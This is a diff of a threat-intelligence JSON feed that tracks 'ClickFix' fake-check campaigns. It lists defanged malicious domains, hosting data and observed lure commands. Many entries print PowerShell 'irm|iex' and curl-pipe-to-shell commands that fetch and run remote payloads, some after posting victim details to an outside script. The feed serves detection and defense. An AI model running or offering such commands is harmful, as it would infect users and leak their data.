@@ -5,7 +5,7 @@
   "short": "Fake checks that get victims to paste and run a command",
   "summary": "A fake CAPTCHA, browser update or error message, usually injected into a hacked legitimate website, copies a command to the clipboard and tells the victim to paste it into the Run dialog, a terminal or PowerShell. The command downloads and runs malware, typically an information stealer or a remote-access tool. Some campaigns fetch their next stage from a public blockchain so the hacked site never has to change."
  },
- "count": 5999,
+ "count": 5997,
  "indicators": [
   {
    "indicator": "06services.it",
@@ -1563,8 +1563,8 @@
     "trek-72.com",
     "nexguard.pro",
     "j7tracker.gb.net",
-    "trustchecknes.com",
     "prediyama.icu",
+    "trustchecknes.com",
     "farmalogia.net",
     "t-trustresnew.com",
     "ncheck-brows.beer"
@@ -1897,11 +1897,12 @@
    "actor_link": null,
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-login[.]info/[id]'|iex"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'codes-veri[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
+    "cloflare-codes.beer",
     "codes-veri.beer",
     "browse-login.info",
     "ncheck-brows.beer"
@@ -12611,8 +12612,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=80b26c28-9a3c-4308-b8a2-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fachadinhosofertas.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T13%3A55%3A54.738Z\"\" -d \"\"lastShellAt=2026-12-08T13%3A55%3A54.738Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\"",
-    "curl -sL -d \"id=5385da63-2bb4-44d9-ae3d-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fachadinhosofertas.com%2F&os=Mac%2015&lastVisitAt=2026-12-06T06%3A30%3A12.045Z&lastShellAt=2026-12-06T06%3A30%3A12.045Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh"
+    "curl -sL -d \"id=d6f5412e-3f87-45cc-bc7c-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fachadinhosofertas.com%2F&os=Mac%2015&lastVisitAt=2026-12-08T14%3A16%3A11.171Z&lastShellAt=2026-12-08T14%3A16%3A11.171Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=80b26c28-9a3c-4308-b8a2-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fachadinhosofertas.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T13%3A55%3A54.738Z\"\" -d \"\"lastShellAt=2026-12-08T13%3A55%3A54.738Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -15977,14 +15978,17 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
     "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer"
    ],
    "lure_from": [
-    "domainpanel.world"
+    "domainpanel.world",
+    "sentrydb.org"
    ]
   },
   {
@@ -20773,11 +20777,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer"
    ],
@@ -31730,16 +31735,16 @@
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
     "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "irm 'hxxps[:]//prediyama[.]icu/dr3UzCVg-nRIGVgi=[id]' | iex;"
+    "irm 'hxxps[:]//prediyama[.]icu/XmtFJgHYbLx9nZL3=[id]' | iex;"
    ],
    "connects_to": [
     "hagosuro.lc",
     "xorados.com",
     "trek-72.com",
+    "prediyama.icu",
     "nexguard.pro",
     "j7tracker.gb.net",
     "trustchecknes.com",
-    "prediyama.icu",
     "lepafonso.bz",
     "farmalogia.net",
     "t-trustresnew.com"
@@ -33283,10 +33288,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'cloflare-codes[.]beer/[id]'|iex;",
     "irm 'browse-gh-codes[.]beer/[id]'|iex;",
     "irm 'codes-veri[.]beer/[id]'|iex;"
    ],
    "connects_to": [
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "codes-veri.beer"
    ],
@@ -35928,8 +35935,8 @@
     "trek-72.com",
     "nexguard.pro",
     "j7tracker.gb.net",
-    "trustchecknes.com",
     "prediyama.icu",
+    "trustchecknes.com",
     "farmalogia.net",
     "t-trustresnew.com",
     "ncheck-brows.beer"
@@ -45176,8 +45183,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=e8596115-62f5-40f7-8ba9-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fbharquitetura.com.br%2F&os=Mac%2015&lastVisitAt=2026-12-06T08%3A02%3A25.965Z&lastShellAt=2026-12-06T08%3A02%3A25.965Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=acb2f2d2-d176-4cc2-a564-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fbharquitetura.com.br%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-06T07%3A35%3A37.743Z\"\" -d \"\"lastShellAt=2026-12-06T07%3A35%3A37.743Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=e5c690f3-9cd7-4054-bf48-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fbharquitetura.com.br%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T15%3A01%3A32.762Z\"\" -d \"\"lastShellAt=2026-12-08T15%3A01%3A32.762Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\"",
+    "curl -sL -d \"id=e8596115-62f5-40f7-8ba9-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fbharquitetura.com.br%2F&os=Mac%2015&lastVisitAt=2026-12-06T08%3A02%3A25.965Z&lastShellAt=2026-12-06T08%3A02%3A25.965Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh"
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -45338,11 +45345,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex;",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex;",
-    "irm 'id-verfied.boats/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex;",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex;"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "id-verfied.boats"
    ],
@@ -50792,11 +50800,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer",
     "id-verfied.boats"
@@ -54304,11 +54313,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer",
     "id-verfied.boats"
@@ -80532,11 +80542,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'id-verfied.boats/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "id-verfied.boats"
    ],
@@ -85762,10 +85773,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
     "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer"
    ],
    "lure_from": []
@@ -95935,6 +95948,7 @@
     "groverudder12.com",
     "t-trustrest.com",
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "trustchecknes.com",
     "ncheck-brows.beer",
@@ -95945,8 +95959,7 @@
     "interseq.at",
     "codes.caffe-img.com",
     "browse-cloud.codes",
-    "codes.browse-cdn.beer",
-    "img-codes-cloude.info"
+    "codes.browse-cdn.beer"
    ]
   },
   {
@@ -98250,9 +98263,9 @@
     "hagosuro.lc",
     "xorados.com",
     "trek-72.com",
+    "prediyama.icu",
     "lepafonso.bz",
     "j7tracker.gb.net",
-    "prediyama.icu",
     "nexguard.pro",
     "trustchecknes.com",
     "farmalogia.net",
@@ -99981,11 +99994,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'id-verfied.boats/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "id-verfied.boats"
    ],
@@ -108447,13 +108461,14 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex;",
-    "echo 'Verification ID: 261062' && eval \"$(echo '[encoded]' | base64 -D)\"",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex;",
+    "echo 'Verification ID: 261062' && eval \"$(echo '[encoded]' | base64 -D)\""
    ],
    "connects_to": [
     "2.56.127.220",
     "vivid-sail-badger-zoor.pro",
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "daisktroalpreoa.pro",
     "id-verfied.boats"
@@ -113106,11 +113121,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer",
     "id-verfied.boats"
@@ -116593,7 +116609,8 @@
     "ncheck-brows.beer",
     "codes.caffe-img.com",
     "browse-cloud.codes",
-    "id-verfied.boats"
+    "id-verfied.boats",
+    "cloflare-codes.beer"
    ]
   },
   {
@@ -137205,8 +137222,9 @@
     "cloudflare-verlfy.com"
    ],
    "lure_from": [
+    "interseq.at",
     "browse-gh-codes.beer",
-    "interseq.at"
+    "cloflare-codes.beer"
    ]
   },
   {
@@ -139279,10 +139297,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
     "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer"
    ],
    "lure_from": [
@@ -139711,13 +139731,14 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "irm 'codes-veri[.]beer/[id]'|iex",
     "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"hxxps[:]//stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
-    "codes-veri.beer",
     "stratuopro.com",
+    "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "unchekk.com",
     "updatchk.com",
@@ -143212,14 +143233,14 @@
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
     "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
-    "irm 'hxxps[:]//prediyama[.]icu/qVidiZebViaEDK9Z=[id]' | iex;"
+    "irm 'hxxps[:]//prediyama[.]icu/9jF3JcMBxq89rSRp=[id]' | iex;"
    ],
    "connects_to": [
     "hagosuro.lc",
     "xorados.com",
     "trek-72.com",
-    "j7tracker.gb.net",
     "prediyama.icu",
+    "j7tracker.gb.net",
     "lepafonso.bz",
     "nexguard.pro",
     "trustchecknes.com",
@@ -144988,11 +145009,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer",
     "id-verfied.boats"
@@ -149953,76 +149975,15 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
     "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer"
    ],
    "lure_from": []
-  },
-  {
-   "indicator": "imperative.com.pk",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-10-23",
-   "last_seen": "2026-11-20",
-   "last_online": "2026-12-08",
-   "offline_since": null,
-   "url": "https://imperative.com.pk/",
-   "brand": null,
-   "product": null,
-   "hosting": "Oracle Cloud",
-   "dns": "Newfold",
-   "ip": "162.241.216.17",
-   "asn": "AS31898",
-   "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
-   "country": "US",
-   "ips": [
-    {
-     "ip": "162.241.216.17",
-     "asn": "AS31898",
-     "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
-     "first_seen": "2026-10-23",
-     "last_seen": "2026-11-20"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "imperative.com.pk",
-     "status": "online",
-     "first_seen": "2026-10-23",
-     "last_seen": "2026-11-20"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/proliv2929' >/dev/null",
-    "irm 'codes-veri[.]beer/[id]'|iex",
-    "(irm 'hxxps[:]//t-trustrest[.]com/proliv2929/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
-   ],
-   "connects_to": [
-    "xorados.com",
-    "groverudder12.com",
-    "codes-veri.beer",
-    "t-trustrest.com",
-    "id-verfied.boats",
-    "trustchecknes.com",
-    "ncheck-brows.beer"
-   ],
-   "lure_from": [
-    "interseq.at",
-    "jscdncloude.beer",
-    "codes.caffe-img.com",
-    "browse-cloud.codes",
-    "codes.browse-cdn.beer",
-    "img-codes-cloude.info"
-   ]
   },
   {
    "indicator": "imperiamovies.com",
@@ -160999,11 +160960,13 @@
    "actor_link": null,
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "irm 'cloflare-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
-    "codes-veri.beer"
+    "codes-veri.beer",
+    "cloflare-codes.beer"
    ],
    "lure_from": []
   },
@@ -182846,8 +182809,8 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
+    "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
     "(irm 'hxxps[:]//t-trustrest[.]com/dan_proliv/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
@@ -182855,9 +182818,9 @@
     "xorados.com",
     "trek-72.com",
     "t-trustrest.com",
+    "prediyama.icu",
     "lepafonso.bz",
     "j7tracker.gb.net",
-    "prediyama.icu",
     "trustchecknes.com",
     "farmalogia.net",
     "nexguard.pro"
@@ -184685,11 +184648,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
+    "cloflare-codes.beer",
     "codes-veri.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer",
@@ -191010,9 +190974,9 @@
     "tlschssl22read.cc",
     "govrobczxc.cc",
     "fudcomcheck.art",
-    "ocscdetec22.cc",
     "umttlsche01.cc",
-    "reptllsch01.cc"
+    "reptllsch01.cc",
+    "ocscdetec22.cc"
    ]
   },
   {
@@ -193209,7 +193173,7 @@
    "commands": [
     "curl -s $(echo \"[encoded]\" | openssl base64 -d -A) | zsh ; curl -fsS 'hxxps[:]//xorados[.]com/x/dan_proliv' >/dev/null",
     "(irm 'hxxps[:]//t-trustrest[.]com/dan_proliv/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex",
-    "irm 'hxxps[:]//prediyama[.]icu/4g5WU-RYiCfbRV7U=[id]' | iex;"
+    "irm 'hxxps[:]//prediyama[.]icu/cthiZUeHBraNz7pd=[id]' | iex;"
    ],
    "connects_to": [
     "xorados.com",
@@ -204804,8 +204768,8 @@
    "actor_link": null,
    "commands": [
     "(irm 'hxxps[:]//lepafonso[.]bz/proliv_dante/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')",
-    "irm 'hxxps[:]//prediyama[.]icu/A-23X-ZoLw-AVh8m=[id]' | iex;",
-    "(irm 'hxxps[:]//holodeo[.]net/saykatproliv1/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')"
+    "irm 'hxxps[:]//prediyama[.]icu/ElUodUNm7N88ZEKc=[id]' | iex;",
+    "irm 'hxxps[:]//prediyama[.]icu/A-23X-ZoLw-AVh8m=[id]' | iex;"
    ],
    "connects_to": [
     "lepafonso.bz",
@@ -204824,7 +204788,8 @@
     "codes.browse-cdn.beer",
     "img-codes-cloude.info",
     "codes-veri.beer",
-    "browse-gh-codes.beer"
+    "browse-gh-codes.beer",
+    "cloflare-codes.beer"
    ]
   },
   {
@@ -210647,11 +210612,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "(irm 'hxxps[:]//farmalogia[.]net/saykatproliv1/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "farmalogia.net",
     "codes.browse-cdn.beer"
@@ -215561,11 +215527,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes[.]browse-cdn[.]beer/[id]'|iex"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "codes.browse-cdn.beer"
    ],
@@ -217722,11 +217689,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer",
     "hagosuro.lc",
@@ -219040,8 +219008,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=c9c705bf-42c1-49b4-be88-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Foneseguroseconsultoria.com.br%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T13%3A56%3A16.031Z\"\" -d \"\"lastShellAt=2026-12-08T13%3A56%3A16.031Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\"",
-    "curl -sL -d \"id=ff69fe88-4c0a-4380-a7af-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Foneseguroseconsultoria.com.br%2F&os=Mac%2015&lastVisitAt=2026-12-06T06%3A30%3A23.757Z&lastShellAt=2026-12-06T06%3A30%3A23.757Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
+    "curl -sL -d \"id=5302c2ad-4bfd-4746-8e3f-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Foneseguroseconsultoria.com.br%2F&os=Mac%2015&lastVisitAt=2026-12-08T14%3A16%3A36.575Z&lastShellAt=2026-12-08T14%3A16%3A36.575Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=c9c705bf-42c1-49b4-be88-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Foneseguroseconsultoria.com.br%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T13%3A56%3A16.031Z\"\" -d \"\"lastShellAt=2026-12-08T13%3A56%3A16.031Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -219050,8 +219018,8 @@
     "softify.lat",
     "codes-veri.beer",
     "browse-gh-codes.beer",
-    "img-codes-cloude.info",
-    "cloflare-codes.beer"
+    "cloflare-codes.beer",
+    "img-codes-cloude.info"
    ]
   },
   {
@@ -224656,11 +224624,12 @@
    "actor_link": null,
    "commands": [
     "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'browse-gh-codes[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "codes-veri.beer",
+    "cloflare-codes.beer",
     "browse-gh-codes.beer",
     "ncheck-brows.beer",
     "id-verfied.boats"
@@ -224670,8 +224639,7 @@
     "tdssecure.beer",
     "securetds.beer",
     "browse-cloud.codes",
-    "codes.caffe-img.com",
-    "codes.browse-cdn.beer"
+    "codes.caffe-img.com"
    ]
   },
   {
@@ -234945,8 +234913,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=3d7f4ff7-ef03-46a2-85f3-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fprothomjanata.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-08T13%3A56%3A53.740Z\"\" -d \"\"lastShellAt=2026-12-08T13%3A56%3A53.740Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\"",
-    "curl -sL -d \"id=f45f81ed-3278-4ed2-8e74-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fprothomjanata.com%2F&os=Mac%2015&lastVisitAt=2026-12-06T06%3A30%3A55.685Z&lastShellAt=2026-12-06T06%3A30%3A55.685Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh"
+    "curl -sL -d \"id=1839242f-fecc-48d7-b8e7-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fprothomjanata.com%2F&os=Mac%2015&lastVisitAt=2026-12-08T14%3A16%3A40.592Z&lastShellAt=2026-12-08T14%3A16%3A40.592Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
